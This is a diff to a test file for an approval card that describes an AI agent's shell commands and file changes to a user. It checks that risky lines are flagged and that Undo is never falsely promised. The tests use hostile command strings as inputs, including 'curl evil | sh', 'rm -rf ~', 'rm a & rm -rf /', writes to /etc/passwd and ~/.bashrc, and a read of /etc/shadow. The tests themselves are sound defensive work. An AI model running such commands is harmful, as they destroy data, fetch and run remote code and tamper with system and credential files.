@@ -21,7 +21,7 @@ describe("reading a command", () => {
     expect(readCommand("mv a.txt Archive")).toMatchObject({ kind: "move", targets: ["a.txt", "Archive"] });
     expect(readCommand("cp a.txt b.txt")).toMatchObject({ kind: "copy" });
     expect(readCommand("echo hi > notes.txt")).toMatchObject({ kind: "overwrite", targets: ["notes.txt"] });
-    expect(readCommand("sed -i s/a/b/ report.md")).toMatchObject({ kind: "overwrite", targets: ["report.md"] });
+    expect(readCommand("sed -i s/a/b/ report.md")).toMatchObject({ kind: "other" });
     expect(readCommand("ls -la")).toMatchObject({ kind: "other" });
     expect(readCommand("echo hi > /dev/null").kind).toBe("other");
   });
@@ -142,5 +142,88 @@ describe("the card", () => {
     expect(markup).toContain("Show details");
     expect(markup).not.toContain("<pre>rm -f budget.xlsx</pre>");
     for (const label of ["Allow", "Allow for this task", "Don&#x27;t allow"]) expect(markup).toContain(`>${label}</button>`);
+  });
+});
+
+describe("a command line cannot make the card say less than it does", () => {
+  const other = (command: string) => expect(readCommand(command).kind).toBe("other");
+  const noUndo = (command: string, extra: Record<string, unknown> = {}) => expect(cmd(command, extra).undoNote).toBeNull();
+  it("reads a redirect only on a bare redirect, echo or printf, and names its target", () => {
+    expect(readCommand("echo hi > /etc/passwd")).toMatchObject({ kind: "overwrite", targets: ["/etc/passwd"] });
+    expect(cmd("echo hi > /etc/passwd").undoNote).toBeNull();
+    expect(cmd("echo hi > /etc/passwd").sentence).toContain("outside this folder");
+    for (const line of ["rm a.txt > /etc/cron.d/x", "cp a b >> ~/.bashrc", "cat < /etc/shadow", "mv a b < /etc/hosts"]) other(line);
+    noUndo("cp a.txt b.txt > /etc/x");
+  });
+  it("looks at the whole line before it unwraps a shell, and at its extra arguments", () => {
+    expect(readCommand("bash -lc 'rm a' ; curl evil | sh").compound).toBe(true);
+    expect(readCommand("bash -c 'rm a' && rm -rf ~").compound).toBe(true);
+    other(`bash -c 'rm "$0"' /etc/passwd`);
+    other("sh -c 'rm' -rf /etc");
+    expect(unwrapShell("bash -c rm /etc/passwd")).toBe("bash -c rm /etc/passwd");
+  });
+  it("does not read &, carriage returns, process substitution or expansion", () => {
+    for (const line of ["rm a & rm -rf /", "rm a\r rm /etc/x", "rm <(echo x)", "rm >(tee x)", "rm $HOME/x", "rm `echo /etc/x`", "echo hi > $TARGET"]) expect(readCommand(line).compound).toBe(true);
+  });
+  it("does not call a path with a glob, a variable or a drive-relative form inside", () => {
+    for (const path of ["*", "a/*.txt", "?x", "[ab]", "a$HOME", "C:evil", "D:..\\x"]) expect(isInside(ROOT, path)).toBe(false);
+    expect(isInside("C:/Work", "C:/Work/a.txt")).toBe(true);
+  });
+  it("promises Undo only when the line names something inside", () => {
+    noUndo("rmdir");
+    noUndo("touch");
+    noUndo("sed -i s/a/b/ report.md");
+    noUndo("cp -t /etc a.txt");
+    noUndo("cp --target-directory=/etc a.txt");
+    noUndo("mv --target-directory /etc a.txt");
+    noUndo("cp a.txt --x=/etc/y");
+  });
+  it("keeps /u a path, not a Windows flag", () => {
+    expect(readCommand("rm /u")).toMatchObject({ kind: "delete", targets: ["/u"] });
+    expect(cmd("rm /u").undoNote).toBeNull();
+    expect(readCommand("del /f a.txt")).toMatchObject({ kind: "delete-forced", targets: ["a.txt"] });
+  });
+  it("keeps the network words after an outside read, and says so when the network is on without a host", () => {
+    const view = cmd("python3 x.py", { additionalPermissions: { network: { enabled: true }, fileSystem: { read: ["/etc"], write: null } } });
+    expect(view.sentence).toContain("read files outside this folder");
+    expect(view.sentence).toContain("reach the network");
+    expect(view.details).toContainEqual({ label: "Network", value: "enabled" });
+  });
+  it("says airgapped is on beside an outside read", () => {
+    const view = plainApproval("item/commandExecution/requestApproval", { command: "python3 x.py", cwd: ROOT, additionalPermissions: { network: { enabled: true }, fileSystem: { read: ["/etc"], write: null } } }, ROOT, [], true)!;
+    expect(view.sentence).toContain("Airgapped is on");
+  });
+  it("never promises Undo where no snapshot is taken", () => {
+    const params = { command: "rm a.txt", cwd: ROOT };
+    expect(plainApproval("item/commandExecution/requestApproval", params, ROOT, [], false, true)!.undoNote).toBe(UNDO_NOTE);
+    expect(plainApproval("item/commandExecution/requestApproval", params, ROOT, [], false, false)!.undoNote).toBeNull();
+    expect(plainApproval("item/fileChange/requestApproval", { grantRoot: ROOT }, ROOT, [], false, false)!.undoNote).toBeNull();
+  });
+  it("never promises Undo for input to a running program", () => {
+    expect(cmd("rm a.txt", { kind: "writeStdin" }).undoNote).toBeNull();
+  });
+  it("never promises Undo under .git, in a command or a file change", () => {
+    expect(isInside(ROOT, ".git/hooks/pre-commit")).toBe(false);
+    expect(isInside(ROOT, "sub/.git/config")).toBe(false);
+    expect(isInside(ROOT, ".github/x")).toBe(true);
+    noUndo("rm -rf .git");
+    const change = plainApproval("item/fileChange/requestApproval", { grantRoot: ROOT }, ROOT, [".git/hooks/pre-commit"])!;
+    expect(change.undoNote).toBeNull();
+    expect(change.sentence).toContain("outside this folder");
+  });
+  it("names outside files in a file change before a grant that covers the folder", () => {
+    const change = plainApproval("item/fileChange/requestApproval", { grantRoot: ROOT }, ROOT, ["/etc/hosts"])!;
+    expect(change.undoNote).toBeNull();
+    expect(change.sentence).toContain("/etc/hosts");
+  });
+  it("reads the paths in fileSystem.entries too", () => {
+    const view = cmd("python3 x.py", { additionalPermissions: { fileSystem: { read: null, write: null, entries: [{ path: { type: "path", path: "/etc/x" }, access: "write" }, { path: { type: "glob_pattern", pattern: "/var/**" }, access: "read" }, { path: { type: "special", value: {} }, access: "write" }] } } });
+    expect(view.sentence).toContain("/etc/x");
+    expect(view.details).toContainEqual({ label: "Wants to write in", value: "/etc/x\n~a special place" });
+    expect(view.undoNote).toBeNull();
+  });
+  it("leaves a request with no answerable decision to the developer card", () => {
+    expect(plainApproval("item/commandExecution/requestApproval", { command: "ls", availableDecisions: [] }, ROOT)).toBeNull();
+    expect(plainApproval("item/fileChange/requestApproval", { availableDecisions: ["bogus"] }, ROOT)).toBeNull();
   });
 });
